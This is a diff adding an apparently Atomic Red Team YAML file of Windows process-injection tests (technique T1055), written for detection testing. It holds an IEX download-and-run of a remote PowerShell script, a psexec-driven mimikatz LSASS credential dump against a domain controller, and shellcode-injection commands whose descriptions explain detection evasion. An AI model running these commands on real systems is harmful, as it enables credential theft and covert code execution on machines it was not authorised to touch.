@@ -1,0 +1,333 @@
+technique_id: T1055
+name: Process Injection
+platform: windows
+tests:
+- name: Shellcode execution via VBA
+  description: 'This module injects shellcode into a newly created process and executes.
+    By default the shellcode is created,
+
+    with Metasploit, for use on x86-64 Windows 10 machines.
+
+
+    Note: Due to the way the VBA code handles memory/pointers/injection, a 64bit installation
+    of Microsoft Office
+
+    is required.'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (iwr "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1"
+    -UseBasicParsing)
+
+    Invoke-Maldoc -macroFile "#{txt_path}" -officeProduct "Word" -sub "Execute"
+
+    '
+  cleanup: ''
+  input_arguments:
+    txt_path:
+      description: Path to file containing VBA macro to run
+      type: path
+      default: PathToAtomicsFolder\T1055\src\x64\T1055-macrocode.txt
+- name: Remote Process Injection in LSASS via mimikatz
+  description: 'Use mimikatz to remotely (via psexec) dump LSASS process content for
+    RID 500 via code injection (new thread).
+
+    Especially useful against domain controllers in Active Directory environments.
+
+    It must be executed in the context of a user who is privileged on remote `machine`.
+
+
+    The effect of `/inject` is explained in <https://blog.3or.de/mimikatz-deep-dive-on-lsadumplsa-patch-and-inject.html>'
+  command: '"#{psexec_path}" /accepteula \\#{machine} -c #{mimikatz_path} "lsadump::lsa
+    /inject /id:500" "exit"
+
+    '
+  cleanup: ''
+  input_arguments:
+    machine:
+      description: machine to target (via psexec)
+      type: string
+      default: DC1
+    mimikatz_path:
+      description: Mimikatz windows executable
+      type: path
+      default: '%tmp%\mimikatz\x64\mimikatz.exe'
+    psexec_path:
+      description: Path to PsExec
+      type: string
+      default: PathToAtomicsFolder\..\ExternalPayloads\PsExec.exe
+- name: Section View Injection
+  description: "This test creates a section object in the local process followed by\
+    \ a local section view.\nThe shellcode is copied into the local section view and\
+    \ a remote section view is created in the target process, pointing to the local\
+    \ section view. \nA thread is then created in the target process, using the remote\
+    \ section view as start address."
+  command: '$notepad = Start-Process notepad -passthru
+
+    Start-Process "$PathToAtomicsFolder\T1055\bin\x64\InjectView.exe"
+
+    '
+  cleanup: Stop-Process $notepad.pid
+  input_arguments: {}
+- name: Dirty Vanity process Injection
+  description: "This test used the Windows undocumented remote-fork API RtlCreateProcessReflection\
+    \ to create a cloned process of the parent process\nwith shellcode written in\
+    \ its memory. The shellcode is executed after being forked to the child process.\
+    \ The technique was first presented at \nBlackHat Europe 2022. Shellcode will\
+    \ open a messsage box and a notepad."
+  command: 'Start-Process "$PathToAtomicsFolder\T1055\bin\x64\redVanity.exe" #{pid}
+
+    '
+  cleanup: Get-Process -Name calc, CalculatorApp -ErrorAction SilentlyContinue | Stop-Process
+    -Force
+  input_arguments:
+    pid:
+      description: Parent process ID
+      type: string
+      default: (Start-Process calc.exe -PassThru).Id
+- name: Read-Write-Execute process Injection
+  description: "This test exploited the vulnerability in legitimate PE formats where\
+    \ sections have RWX permission and enough space for shellcode.\nThe RWX injection\
+    \ avoided the use of VirtualAlloc, WriteVirtualMemory, and ProtectVirtualMemory,\
+    \ thus evading detection mechanisms \nthat relied on API call sequences and heuristics.\
+    \ The RWX injection utilises API call sequences: LoadLibrary --> GetModuleInformation\
+    \ --> GetModuleHandleA --> RtlCopyMemory --> CreateThread.\nThe injected shellcode\
+    \ will open a message box and a notepad.\nRWX Process Injection, also known as\
+    \ MockingJay, was introduced to the security community by SecurityJoes.\nMore\
+    \ details can be found at https://www.securityjoes.com/post/process-mockingjay-echoing-rwx-in-userland-to-achieve-code-execution.\n\
+    The original injector and idea were developed for game cheats, as visible at https://github.com/M-r-J-o-h-n/SWH-Injector."
+  command: '$address = (& "$PathToAtomicsFolder\T1055\bin\x64\searchVuln.exe" "$PathToAtomicsFolder\T1055\bin\x64\vuln_dll\"
+    | Out-String | Select-String -Pattern "VirtualAddress: (\w+)").Matches.Groups[1].Value
+
+    & "PathToAtomicsFolder\T1055\bin\x64\RWXinjectionLocal.exe" "#{vuln_dll}" $address
+
+    '
+  cleanup: Get-Process -Name Notepad -ErrorAction SilentlyContinue | Stop-Process
+    -Force
+  input_arguments:
+    vuln_dll:
+      description: vulnerable DLL
+      type: path
+      default: PathToAtomicsFolder\T1055\bin\x64\vuln_dll\msys-2.0.dll
+- name: Process Injection with Go using UuidFromStringA WinAPI
+  description: "Uses WinAPI UuidFromStringA to load shellcode to a memory address\
+    \ then executes the shellcode using EnumSystemLocalesA.\nWith this technique,\
+    \ memory is allocated on the heap and does not use commonly suspicious APIs such\
+    \ as VirtualAlloc, WriteProcessMemory, or CreateThread \n- PoC Credit: (https://github.com/Ne0nd0g/go-shellcode/tree/master#uuidfromstringa)\n\
+    - References: \n  - https://research.nccgroup.com/2021/01/23/rift-analysing-a-lazarus-shellcode-execution-method/\n\
+    \  - https://twitter.com/_CPResearch_/status/1352310521752662018\n  - https://blog.securehat.co.uk/process-injection/shellcode-execution-via-enumsystemlocala"
+  command: '$PathToAtomicsFolder\T1055\bin\x64\UuidFromStringA.exe -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    '
+  input_arguments: {}
+- name: Process Injection with Go using EtwpCreateEtwThread WinAPI
+  description: "Uses EtwpCreateEtwThread function from ntdll.dll to execute shellcode\
+    \ within the application's process.\nThis program loads the DLLs and gets a handle\
+    \ to the used procedures itself instead of using the windows package directly.\n\
+    \nSteps taken with this technique\n1. Allocate memory for the shellcode with VirtualAlloc\
+    \ setting the page permissions to Read/Write\n2. Use the RtlCopyMemory macro to\
+    \ copy the shellcode to the allocated memory space\n3. Change the memory page\
+    \ permissions to Execute/Read with VirtualProtect\n4. Call EtwpCreateEtwThread\
+    \ on shellcode address\n5. Call WaitForSingleObject so the program does not end\
+    \ before the shellcode is executed\n\n- PoC Credit: (https://github.com/Ne0nd0g/go-shellcode/tree/master#EtwpCreateEtwThread)\n\
+    - References: \n  - https://gist.github.com/TheWover/b2b2e427d3a81659942f4e8b9a978dc3\n\
+    \  - https://www.geoffchappell.com/studies/windows/win32/ntdll/api/etw/index.htm"
+  command: '$PathToAtomicsFolder\T1055\bin\x64\EtwpCreateEtwThread.exe -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    '
+  input_arguments: {}
+- name: Remote Process Injection with Go using RtlCreateUserThread WinAPI
+  description: "Executes shellcode in a remote process.\n\nSteps taken with this technique\n\
+    1. Get a handle to the target process\n2. Allocate memory for the shellcode with\
+    \ VirtualAllocEx setting the page permissions to Read/Write\n3. Use the WriteProcessMemory\
+    \ to copy the shellcode to the allocated memory space in the remote process\n\
+    4. Change the memory page permissions to Execute/Read with VirtualProtectEx\n\
+    5. Execute the entrypoint of the shellcode in the remote process with RtlCreateUserThread\n\
+    6. Close the handle to the remote process\n\n- PoC Credit: (https://github.com/Ne0nd0g/go-shellcode/tree/master#rtlcreateuserthread)\n\
+    - References: \n  - https://www.cobaltstrike.com/blog/cobalt-strikes-process-injection-the-details-cobalt-strike"
+  command: '$process = Start-Process #{spawn_process_path} -passthru
+
+    $PathToAtomicsFolder\T1055\bin\x64\RtlCreateUserThread.exe -pid $process.Id -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    Stop-Process -Name #{spawn_process_name} -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    spawn_process_path:
+      description: Path of the binary to spawn
+      type: string
+      default: C:\Windows\System32\werfault.exe
+    spawn_process_name:
+      description: Name of the process spawned
+      type: string
+      default: werfault
+- name: Remote Process Injection with Go using CreateRemoteThread WinAPI
+  description: "Leverages the Windows CreateRemoteThread function from Kernel32.dll\
+    \ to execute shellocde in a remote process.\n\nThis application leverages functions\
+    \ from the golang.org/x/sys/windows package, where feasible, like the windows.OpenProcess().\n\
+    \nSteps taken with this technique\n1. Get a handle to the target process\n2. Allocate\
+    \ memory for the shellcode with VirtualAllocEx setting the page permissions to\
+    \ Read/Write\n3. Use the WriteProcessMemory to copy the shellcode to the allocated\
+    \ memory space in the remote process\n4. Change the memory page permissions to\
+    \ Execute/Read with VirtualProtectEx\n5. Execute the entrypoint of the shellcode\
+    \ in the remote process with CreateRemoteThread\n6. Close the handle to the remote\
+    \ process\n\n- PoC Credit: (https://github.com/Ne0nd0g/go-shellcode#createremotethread)\n\
+    \ - References:\n  - https://www.ired.team/offensive-security/code-injection-process-injection/process-injection"
+  command: '$process = Start-Process #{spawn_process_path} -passthru
+
+    $PathToAtomicsFolder\T1055\bin\x64\CreateRemoteThread.exe -pid $process.Id -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    Stop-Process -Name #{spawn_process_name} -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    spawn_process_path:
+      description: Path of the binary to spawn
+      type: string
+      default: C:\Windows\System32\werfault.exe
+    spawn_process_name:
+      description: Name of the process spawned
+      type: string
+      default: werfault
+- name: Remote Process Injection with Go using CreateRemoteThread WinAPI (Natively)
+  description: 'Leverages the Windows CreateRemoteThread function from Kernel32.dll
+    to execute shellcode in a remote process.
+
+
+    This program loads the DLLs and gets a handle to the used procedures itself instead
+    of using the windows package directly.
+
+
+    1. Get a handle to the target process
+
+    2. Allocate memory for the shellcode with VirtualAllocEx setting the page permissions
+    to Read/Write
+
+    3. Use the WriteProcessMemory to copy the shellcode to the allocated memory space
+    in the remote process
+
+    4. Change the memory page permissions to Execute/Read with VirtualProtectEx
+
+    5. Execute the entrypoint of the shellcode in the remote process with CreateRemoteThread
+
+    6. Close the handle to the remote process
+
+
+    - PoC Credit: (https://github.com/Ne0nd0g/go-shellcode#createremotethreadnative)'
+  command: '$process = Start-Process #{spawn_process_path} -passthru
+
+    $PathToAtomicsFolder\T1055\bin\x64\CreateRemoteThreadNative.exe -pid $process.Id
+    -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    Stop-Process -Name #{spawn_process_name} -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    spawn_process_path:
+      description: Path of the binary to spawn
+      type: string
+      default: C:\Windows\System32\werfault.exe
+    spawn_process_name:
+      description: Name of the process spawned
+      type: string
+      default: werfault
+- name: Process Injection with Go using CreateThread WinAPI
+  description: 'This program executes shellcode in the current process using the following
+    steps
+
+    1. Allocate memory for the shellcode with VirtualAlloc setting the page permissions
+    to Read/Write
+
+    2. Use the RtlCopyMemory macro to copy the shellcode to the allocated memory space
+
+    3. Change the memory page permissions to Execute/Read with VirtualProtect
+
+    4. Call CreateThread on shellcode address
+
+    5. Call WaitForSingleObject so the program does not end before the shellcode is
+    executed
+
+
+    This program leverages the functions from golang.org/x/sys/windows to call Windows
+    procedures instead of manually loading them
+
+
+    - PoC Credit: (https://github.com/Ne0nd0g/go-shellcode#createthread)'
+  command: '$PathToAtomicsFolder\T1055\bin\x64\CreateThread.exe -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    '
+  input_arguments: {}
+- name: Process Injection with Go using CreateThread WinAPI (Natively)
+  description: 'This program executes shellcode in the current process using the following
+    steps
+
+    1. Allocate memory for the shellcode with VirtualAlloc setting the page permissions
+    to Read/Write
+
+    2. Use the RtlCopyMemory macro to copy the shellcode to the allocated memory space
+
+    3. Change the memory page permissions to Execute/Read with VirtualProtect
+
+    4. Call CreateThread on shellcode address
+
+    5. Call WaitForSingleObject so the program does not end before the shellcode is
+    executed
+
+
+    This program loads the DLLs and gets a handle to the used procedures itself instead
+    of using the windows package directly.
+
+
+    - PoC Credit: (https://github.com/Ne0nd0g/go-shellcode#createthreadnative)'
+  command: '$PathToAtomicsFolder\T1055\bin\x64\CreateThreadNative.exe -debug
+
+    '
+  cleanup: 'Stop-Process -Name CalculatorApp -ErrorAction SilentlyContinue
+
+    '
+  input_arguments: {}
+- name: UUID custom process Injection
+  description: 'The UUIDs Process Injection code was first introduced by the NCC Group.
+    The code can be stored in UUID forms on the heap and converted back to binary
+    via UuidFromStringA at runtime. In this new custom version of UUID injection,
+    EnumSystemLocalesA is the only API called to execute the code. We used custom
+    UuidToString and UuidFromString implementations to avoid using UuidFromStringA
+    and RPCRT4.dll, thereby eliminating the static signatures. This technique also
+    avoided the use of VirtualAlloc, WriteProcessMemory and CreateThread
+
+
+    The injected shellcode will open a message box and a notepad.
+
+
+    Reference to NCC Group: https://research.nccgroup.com/2021/01/23/rift-analysing-a-lazarus-shellcode-execution-method/
+
+    Concept from: http://ropgadget.com/posts/abusing_win_functions.html'
+  command: 'Start-Process "#{exe_binary}"
+
+    Start-Sleep -Seconds 7
+
+    Get-Process -Name Notepad -ErrorAction SilentlyContinue | Stop-Process -Force'
+  cleanup: Get-Process -Name Notepad -ErrorAction SilentlyContinue | Stop-Process
+    -Force
+  input_arguments:
+    exe_binary:
+      description: PE binary
+      type: path
+      default: PathToAtomicsFolder\T1055\bin\x64\uuid_injection.exe
